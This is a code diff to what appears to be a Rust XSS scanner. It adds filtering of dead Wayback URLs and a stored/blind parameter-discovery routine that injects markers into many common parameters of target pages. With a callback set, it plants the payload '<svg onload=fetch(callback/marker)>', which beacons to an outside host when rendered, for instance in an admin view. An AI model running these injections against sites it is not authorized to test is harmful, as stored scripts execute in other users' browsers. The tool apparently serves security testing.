@@ -16,6 +16,9 @@ pub struct DomainReport {
     pub forms_found: usize,
     pub js_endpoints: usize,
     pub wayback_urls: usize,
+    /// Archived URLs dropped by the live pre-check (404/410/unreachable)
+    #[serde(default)]
+    pub wayback_dead_filtered: usize,
     pub common_paths_found: Vec<String>,
     pub params_discovered: Vec<String>,
     pub scan_targets: usize,
@@ -309,5 +312,240 @@ mod tests {
             "https://e.com/comments".into()];
         let c = stored_candidate_pages(&urls, 10);
         assert_eq!(c.len(), 2, "{c:?}");
+    }
+}
+
+
+/// Live pre-check for Wayback seeds: HEAD (GET fallback on 405/501)
+/// the first `limit` URLs (param'd ones first -- they matter most),
+/// drop 404/410/unreachable so dead archive URLs don't waste crawl
+/// budget. URLs beyond `limit` are kept unchecked. Returns
+/// (kept, dead_count).
+pub async fn filter_live_urls(
+    fetcher: &crate::crawler::Fetcher<'_>,
+    urls: Vec<String>,
+    limit: usize,
+) -> (Vec<String>, usize) {
+    if limit == 0 || urls.is_empty() {
+        return (urls, 0);
+    }
+    // param'd URLs first, stable within groups
+    let mut ordered = urls;
+    ordered.sort_by_key(|u| if u.contains('?') { 0 } else { 1 });
+    let (check, rest) = if ordered.len() > limit {
+        let rest = ordered.split_off(limit);
+        (ordered, rest)
+    } else {
+        (ordered, Vec::new())
+    };
+    let mut set = tokio::task::JoinSet::new();
+    for (i, u) in check.iter().enumerate() {
+        let client = fetcher.client.clone();
+        let cookie = fetcher.cookie.map(|s| s.to_string());
+        let headers: Vec<String> = fetcher.headers.to_vec();
+        let rate_limiter = fetcher.rate_limiter.clone();
+        let u = u.clone();
+        set.spawn(async move {
+            let f = crate::crawler::Fetcher {
+                client: &client, cookie: cookie.as_deref(), headers: &headers, rate_limiter };
+            let alive = match Url::parse(&u) {
+                Ok(parsed) => match f.head_status(&parsed).await {
+                    Some(405) | Some(501) | None => {
+                        // HEAD rejected/failed: confirm with GET
+                        matches!(f.get(&parsed).await, Some((c, _, _)) if c != 404 && c != 410)
+                    }
+                    Some(c) => c != 404 && c != 410,
+                },
+                Err(_) => false,
+            };
+            (i, alive)
+        });
+    }
+    let mut alive_flags = vec![false; check.len()];
+    while let Some(j) = set.join_next().await {
+        if let Ok((i, alive)) = j {
+            alive_flags[i] = alive;
+        }
+    }
+    let mut kept: Vec<String> = Vec::new();
+    let mut dead = 0usize;
+    for (u, alive) in check.into_iter().zip(alive_flags) {
+        if alive {
+            kept.push(u);
+        } else {
+            dead += 1;
+        }
+    }
+    kept.extend(rest);
+    (kept, dead)
+}
+
+/// Non-reflecting parameter discovery via stored/blind markers.
+/// Reflection discovery misses params that are stored and rendered
+/// later (or only fire in an admin view). Here each path gets ONE
+/// request carrying every common param with a distinct marker
+/// payload; afterwards the check pages (listing/admin + the path
+/// itself) are re-fetched and any marker found proves that param is
+/// stored. With a blind callback, each marker payload also beacons
+/// `{callback}/{marker}` -- those params become candidates (the
+/// callback hit, if any, confirms them out-of-band).
+/// Returns (target URLs, "path?param (stored|blind-candidate)").
+pub async fn discover_params_stored(
+    fetcher: &crate::crawler::Fetcher<'_>,
+    page_urls: &[String],
+    check_urls: &[String],
+    max_paths: usize,
+    blind: Option<&str>,
+) -> (Vec<String>, Vec<String>) {
+    let mut paths: Vec<Url> = Vec::new();
+    let mut seen_paths = BTreeSet::new();
+    for u in page_urls {
+        if let Ok(parsed) = Url::parse(u) {
+            if is_static_asset(&parsed) { continue; }
+            let key = format!("{}://{}{}", parsed.scheme(), parsed.authority(), parsed.path());
+            if seen_paths.insert(key) {
+                let mut bare = parsed.clone();
+                bare.set_query(None);
+                bare.set_fragment(None);
+                paths.push(bare);
+                if paths.len() >= max_paths { break; }
+            }
+        }
+    }
+    if paths.is_empty() {
+        return (Vec::new(), Vec::new());
+    }
+    // Inject: one request per path, distinct marker per param.
+    // (base, param, marker)
+    let mut injected: Vec<(Url, String, String)> = Vec::new();
+    let mut set = tokio::task::JoinSet::new();
+    for base in &paths {
+        let markers: Vec<(String, String)> = COMMON_PARAMS.iter()
+            .map(|p| (p.to_string(), format!("xssferretpd{}", crate::payloads::random_marker(10))))
+            .collect();
+        for (param, marker) in &markers {
+            injected.push((base.clone(), param.clone(), marker.clone()));
+        }
+        let mut probe = base.clone();
+        probe.query_pairs_mut().extend_pairs(markers.iter().map(|(k, marker)| {
+            let value = match blind {
+                Some(cb) => format!(
+                    "{marker}<svg onload=fetch('{}/{marker}')>",
+                    cb.trim_end_matches('/')),
+                None => marker.clone(),
+            };
+            (k.as_str(), value)
+        }).collect::<Vec<_>>().iter().map(|(k, v)| (*k, v.as_str())));
+        let client = fetcher.client.clone();
+        let cookie = fetcher.cookie.map(|s| s.to_string());
+        let headers: Vec<String> = fetcher.headers.to_vec();
+        let rate_limiter = fetcher.rate_limiter.clone();
+        set.spawn(async move {
+            let f = crate::crawler::Fetcher {
+                client: &client, cookie: cookie.as_deref(), headers: &headers, rate_limiter };
+            let _ = f.get(&probe).await;
+        });
+    }
+    while set.join_next().await.is_some() {}
+
+    // Re-fetch check pages + each injected path; look for markers.
+    let mut check: Vec<Url> = Vec::new();
+    for u in check_urls {
+        if let Ok(parsed) = Url::parse(u) {
+            if !check.contains(&parsed) { check.push(parsed); }
+        }
+    }
+    for base in &paths {
+        if !check.contains(base) { check.push(base.clone()); }
+    }
+    let mut bodies = String::new();
+    let mut set = tokio::task::JoinSet::new();
+    for u in check {
+        let client = fetcher.client.clone();
+        let cookie = fetcher.cookie.map(|s| s.to_string());
+        let headers: Vec<String> = fetcher.headers.to_vec();
+        let rate_limiter = fetcher.rate_limiter.clone();
+        set.spawn(async move {
+            let f = crate::crawler::Fetcher {
+                client: &client, cookie: cookie.as_deref(), headers: &headers, rate_limiter };
+            f.get(&u).await.map(|(_, b, _)| b).unwrap_or_default()
+        });
+    }
+    while let Some(j) = set.join_next().await {
+        if let Ok(b) = j {
+            bodies.push_str(&b);
+            bodies.push('\n');
+        }
+    }
+
+    let mut targets = Vec::new();
+    let mut found = Vec::new();
+    for (base, param, marker) in &injected {
+        if bodies.contains(marker.as_str()) {
+            let mut target = base.clone();
+            target.query_pairs_mut().append_pair(param, "test");
+            let t = target.to_string();
+            if !targets.contains(&t) {
+                targets.push(t);
+                found.push(format!("{}?{} (stored)", base.path(), param));
+            }
+        } else if blind.is_some() {
+            // No local proof, but a beacon payload was planted: keep
+            // the param as a candidate target for the normal scan.
+            let mut target = base.clone();
+            target.query_pairs_mut().append_pair(param, "test");
+            let t = target.to_string();
+            if !targets.contains(&t) {
+                targets.push(t);
+                found.push(format!("{}?{} (blind-candidate)", base.path(), param));
+            }
+        }
+    }
+    targets.sort();
+    found.sort();
+    (targets, found)
+}
+
+#[cfg(test)]
+mod live_filter_tests {
+    use super::*;
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+
+    #[tokio::test]
+    async fn wayback_dead_urls_filtered() {
+        // tiny local server: /alive -> 200, everything else -> 404,
+        // HEAD supported. No external network.
+        let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let port = listener.local_addr().unwrap().port();
+        tokio::spawn(async move {
+            loop {
+                let Ok((mut sock, _)) = listener.accept().await else { break };
+                tokio::spawn(async move {
+                    let mut buf = [0u8; 2048];
+                    let n = sock.read(&mut buf).await.unwrap_or(0);
+                    let req = String::from_utf8_lossy(&buf[..n]).to_string();
+                    let code = if req.contains("/alive") { "200 OK" } else { "404 Not Found" };
+                    let _ = sock.write_all(
+                        format!("HTTP/1.1 {code}\r\nContent-Length: 2\r\nConnection: close\r\n\r\nok")
+                            .as_bytes()).await;
+                });
+            }
+        });
+        let client = reqwest::Client::new();
+        let fetcher = crate::crawler::Fetcher {
+            client: &client, cookie: None, headers: &[], rate_limiter: None };
+        let urls = vec![
+            format!("http://127.0.0.1:{port}/dead1"),
+            format!("http://127.0.0.1:{port}/alive?q=1"),
+            format!("http://127.0.0.1:{port}/dead2?x=1"),
+        ];
+        let (kept, dead) = filter_live_urls(&fetcher, urls, 10).await;
+        assert_eq!(dead, 2, "{kept:?}");
+        assert_eq!(kept.len(), 1);
+        assert!(kept[0].contains("/alive"));
+        // limit 0 = no checking
+        let (kept2, dead2) = filter_live_urls(
+            &fetcher, vec![format!("http://127.0.0.1:{port}/dead")], 0).await;
+        assert_eq!((kept2.len(), dead2), (1, 0));
     }
 }
